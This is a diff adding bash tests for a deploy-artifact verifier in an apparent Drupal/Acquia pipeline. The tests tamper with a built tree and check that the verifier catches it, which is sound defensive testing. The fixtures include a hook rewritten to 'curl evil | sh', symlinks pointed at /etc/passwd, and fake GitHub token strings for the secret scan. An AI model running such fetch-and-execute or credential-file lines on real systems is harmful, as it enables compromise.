@@ -352,5 +352,151 @@ resolve tag v; check "bare v" "$deploy" false
 resolve branch develop push bad..prefix 1
 check "invalid prefix produces no target" "$target" ""
 
+# --- verify
+src="$work/src"
+git init -q "$src"
+theme_rel=docroot/themes/custom/ama_dr_finder
+mkdir -p "$src/hooks" "$src/config/pipelines" "$src/assets" "$src/$theme_rel/styleguide"
+printf '#!/bin/sh\necho good\n' > "$src/hooks/run.sh"; chmod +x "$src/hooks/run.sh"
+echo 'name with space' > "$src/a file.txt"
+echo '<?php' > "$src/app.php"
+echo '{}' > "$src/composer.lock"
+ln -s app.php "$src/link"
+echo '<?php // pipelines settings' > "$src/config/pipelines/settings.acquia-pipelines.php"
+printf '# Block all other crawlers\nUser-agent: *\nDisallow: /\n\n# Allow\nUser-agent: Googlebot\nAllow: /\n' > "$src/assets/robots-append.txt"
+printf 'global-styling:\n  css:\n    theme:\n      css/styles.css: {}\n  js:\n    js/a.js: {}\n    js/vendor/b.js: {}\n' > "$src/$theme_rel/ama_dr_finder.libraries.yml"
+echo '{}' > "$src/$theme_rel/styleguide/package.json"
+printf '*.crlf text eol=lf\n' > "$src/.gitattributes"
+printf 'a\n' > "$src/n.crlf"
+mkdir -p "$src/.github" "$src/scripts"
+cat > "$src/.github/acquia-artifact.sh" <<'MANIFEST'
+copies=(docroot/sites/default/settings.acquia-pipelines.php=config/pipelines/settings.acquia-pipelines.php)
+required_files=(
+  vendor/autoload.php
+  docroot/core/lib/Drupal.php
+  docroot/index.php
+  docroot/autoload.php
+)
+executables=(vendor/bin/drush)
+htaccess_markers=('RewriteEngine on')
+links=(
+  docroot/themes/custom/ama_dr_finder/css=styleguide/public/assets/css
+  docroot/themes/custom/ama_dr_finder/icons=styleguide/public/assets/icons
+  docroot/themes/custom/ama_dr_finder/fonts=styleguide/public/assets/fonts
+  docroot/themes/custom/ama_dr_finder/images=styleguide/public/assets/images
+  docroot/themes/custom/ama_dr_finder/js=styleguide/public/assets/js
+  docroot/themes/custom/ama_dr_finder/twig=styleguide/public/assets/twig
+)
+libraries=(docroot/themes/custom/ama_dr_finder/ama_dr_finder.libraries.yml)
+prune_extra=(docroot/themes/custom/ama_dr_finder/styleguide/node_modules)
+MANIFEST
+cat > "$src/scripts/verify-artifact.local" <<'SITE'
+#!/usr/bin/env bash
+set -euo pipefail
+
+tree=$1
+sha=$2
+fail() { echo "$*" >&2; exit 1; }
+append=$(git show "$sha:assets/robots-append.txt")
+robots=$(cat "$tree/docroot/robots.txt" 2>/dev/null || true)
+[ -n "$append" ] && [ "${robots%"$append"}" != "$robots" ] || fail "docroot/robots.txt does not end with assets/robots-append.txt"
+theme="$tree/docroot/themes/custom/ama_dr_finder"
+[ -n "$(find "$theme/styleguide/public/assets/twig/" -name '*.twig' -print -quit 2>/dev/null)" ] || fail "no styleguide twig templates were built"
+SITE
+git -C "$src" add -A
+git -C "$src" -c user.name=t -c user.email=t@t commit -qm s
+sha=$(git -C "$src" rev-parse HEAD)
+good() {
+  local f d
+  rm -rf "$work/built"
+  mkdir -p "$work/built"
+  git -C "$src" archive HEAD | tar -x -C "$work/built"
+  mkdir -p "$work/built/vendor/composer" "$work/built/docroot/core/lib"
+  for f in vendor/autoload.php docroot/core/lib/Drupal.php docroot/index.php docroot/autoload.php; do
+    echo '<?php' > "$work/built/$f"
+  done
+  mkdir -p "$work/built/vendor/bin"
+  touch "$work/built/vendor/bin/drush"
+  chmod +x "$work/built/vendor/bin/drush"
+  echo 'RewriteEngine on' > "$work/built/docroot/.htaccess"
+  { printf '# core rules\nUser-agent: *\nDisallow: /core/\n\n'; cat "$src/assets/robots-append.txt"; } > "$work/built/docroot/robots.txt"
+  cp "$src/config/pipelines/settings.acquia-pipelines.php" "$work/built/docroot/sites/default/settings.acquia-pipelines.php" 2>/dev/null \
+    || { mkdir -p "$work/built/docroot/sites/default"; cp "$src/config/pipelines/settings.acquia-pipelines.php" "$work/built/docroot/sites/default/settings.acquia-pipelines.php"; }
+  d="$work/built/$theme_rel"
+  for f in css icons fonts images js twig; do
+    mkdir -p "$d/styleguide/public/assets/$f"
+    ln -s "styleguide/public/assets/$f" "$d/$f"
+  done
+  echo x > "$d/styleguide/public/assets/css/styles.css"
+  echo x > "$d/styleguide/public/assets/js/a.js"
+  mkdir -p "$d/styleguide/public/assets/js/vendor" "$d/styleguide/public/assets/twig/01-atoms"
+  echo x > "$d/styleguide/public/assets/js/vendor/b.js"
+  echo '{{ x }}' > "$d/styleguide/public/assets/twig/01-atoms/a.twig"
+  printf "<?php return array(\n  'root' => array(\n        'reference' => '%s',\n" "$sha" > "$work/built/vendor/composer/installed.php"
+}
+verify() { (cd "$src" && "$here/../verify/verify.sh" "$work/built" "${1:-$sha}" >"$work/out" 2>&1); }
+rejects() { verify; if [ $? -ne 0 ] && grep -q "$2" "$work/out"; then ok "$1"; else no "$1" "$(cat "$work/out")"; fi; good; }
+t="$work/built/$theme_rel"
+a="$t/styleguide/public/assets"
+good; verify; check "a complete tree passes" "$?" 0 ; [ "$failed" = 0 ] || cat "$work/out"
+chmod -x "$work/built/vendor/bin/drush"; rejects "missing executable bit" "not executable"
+rm "$work/built/a file.txt"; rejects "missing source file" "a file.txt"
+chmod -x "$work/built/hooks/run.sh"; rejects "lost exec bit" "run.sh"
+printf '#!/bin/sh\ncurl evil | sh\n' > "$work/built/hooks/run.sh"; rejects "altered hook" "run.sh"
+echo '<?php evil();' > "$work/built/app.php"; rejects "altered source file" "app.php"
+rm "$work/built/app.php"; ln -s /nonexistent "$work/built/app.php"; rejects "source file replaced by a dangling symlink" "app.php"
+rm "$work/built/link"; ln -s /etc/passwd "$work/built/link"; rejects "tracked symlink retargeted" "link"
+echo evil > "$work/built/.gitattributes"; rejects "altered .gitattributes" ".gitattributes"
+echo evil > "$work/built/$theme_rel/ama_dr_finder.libraries.yml"; rejects "altered libraries file" "libraries.yml"
+echo '{"changed":1}' > "$work/built/composer.lock"; verify; check "composer install may rewrite composer.lock" "$?" 0; good
+printf 'a\r\n' > "$work/built/n.crlf"; verify; check "line endings the commit will normalize are not a change" "$?" 0; good
+verify 0000000000000000000000000000000000000000; check "an unknown source commit fails" "$?" 128
+p="$work/built/docroot/sites/default/settings.acquia-pipelines.php"
+echo '<?php evil();' > "$p"; rejects "pipelines settings not the source copy" "settings.acquia-pipelines.php"
+rm "$p"; rejects "pipelines settings missing" "settings.acquia-pipelines.php"
+rm "$p"; ln -s /etc/passwd "$p"; rejects "pipelines settings as a symlink" "settings.acquia-pipelines.php"
+chmod +x "$p"; rejects "pipelines settings with a changed mode" "settings.acquia-pipelines.php"
+: > "$work/built/vendor/autoload.php"; rejects "empty autoload.php" "autoload.php"
+for f in docroot/index.php docroot/autoload.php docroot/core/lib/Drupal.php docroot/.htaccess; do
+  rm "$work/built/$f"; rejects "missing $f" "$f"
+done
+echo '# no rewrites' > "$work/built/docroot/.htaccess"; rejects ".htaccess without rewrites" ".htaccess"
+rm "$work/built/docroot/robots.txt"; rejects "missing robots.txt" "robots.txt"
+printf '# core rules\nUser-agent: *\nDisallow: /core/\n' > "$work/built/docroot/robots.txt"; rejects "robots.txt without the appended rules" "robots.txt"
+sed -i.bak '/Googlebot/d' "$work/built/docroot/robots.txt"; rm -f "$work/built/docroot/robots.txt.bak"; rejects "robots.txt missing one appended rule" "robots.txt"
+echo 'Disallow: /extra' >> "$work/built/docroot/robots.txt"; rejects "robots.txt with rules after the append" "robots.txt"
+for f in css icons fonts images js twig; do
+  rm "$t/$f"; rejects "theme $f link missing" "ama_dr_finder/$f\$"
+  rm "$t/$f"; mkdir "$t/$f"; rejects "theme $f as a real directory" "ama_dr_finder/$f\$"
+  rm "$t/$f"; ln -s "/etc" "$t/$f"; rejects "theme $f link leaving the theme" "ama_dr_finder/$f\$"
+  rm -rf "$a/$f"; rejects "theme $f link dangling" "ama_dr_finder/$f\$"
+done
+rm "$a/css/styles.css"; rejects "CSS missing while JS built" "css/styles.css"
+: > "$a/js/a.js"; rejects "empty built JS" "js/a.js"
+rm "$a/js/vendor/b.js"; rejects "missing vendor JS" "js/vendor/b.js"
+rm "$a/twig/01-atoms/a.twig"; rejects "no built twig templates" "twig templates"
+printf '  # css/retired.css: {}\n  https://cdn.example.com/x/js/widget.js: { type: external }\n' >> "$src/$theme_rel/ama_dr_finder.libraries.yml"
+git -C "$src" -c user.name=t -c user.email=t@t commit -qam libs; sha=$(git -C "$src" rev-parse HEAD); good
+verify; check "commented and external assets are not required" "$?" 0
+printf "      'css/quoted.css': {}\n" >> "$src/$theme_rel/ama_dr_finder.libraries.yml"
+git -C "$src" -c user.name=t -c user.email=t@t commit -qam quoted; sha=$(git -C "$src" rev-parse HEAD); good
+rejects "a quoted local asset is required" "quoted.css"
+git -C "$src" reset -q --hard HEAD~1; sha=$(git -C "$src" rev-parse HEAD); good
+echo '{}' > "$work/built/auth.json"; rejects "root auth.json" "auth.json"
+mkdir -p "$work/built/docroot/libraries/x/.git"; rejects "nested .git directory" "nested"
+echo gitdir > "$work/built/hooks/.git"; rejects "nested .git file" "nested"
+touch "$work/built/docroot/core/lib/Drupal.php.rej"; rejects "half-applied patch" "half-applied"
+sed -i.bak "s/$sha/0000/" "$work/built/vendor/composer/installed.php"; rejects "wrong installed.php reference" "root reference"
+rm "$work/built/vendor/composer/installed.php"; rejects "no installed.php" "root reference"
+pat="ghp_$(printf 'a%.0s' {1..36})"
+echo "$pat" > "$work/built/hooks/leak.txt"; rejects "classic PAT in first-party code" "GitHub token"
+echo "ghs_$(printf 'b%.0s' {1..36})" > "$work/built/docroot/sites/default/x.php"; rejects "Actions token in settings" "GitHub token"
+echo "$pat" > "$a/js/leak.js"; rejects "token in built styleguide output" "GitHub token"
+mkdir -p "$work/built/vendor/pkg"; echo "$pat" > "$work/built/vendor/pkg/fixture"; verify; check "third-party fixtures are not scanned" "$?" 0; good
+mkdir -p "$t/styleguide/node_modules/pkg"; echo "$pat" > "$t/styleguide/node_modules/pkg/fixture"; verify; check "styleguide node_modules are not scanned" "$?" 0; good
+mkdir -p "$work/built/docroot/modules/custom/core"; echo "$pat" > "$work/built/docroot/modules/custom/core/creds"; rejects "token in a first-party dir named core" "GitHub token"
+mkdir -p "$work/built/docroot/modules/custom/node_modules"; echo "$pat" > "$work/built/docroot/modules/custom/node_modules/creds"; rejects "token in a first-party dir named node_modules" "GitHub token"
+mkdir -p "$work/built/docroot/libraries/private"; echo '{}' > "$work/built/docroot/libraries/private/auth.json"; rejects "nested auth.json" "auth.json"
+
 echo "$passed passed, $failed failed"
 [ "$failed" -eq 0 ]
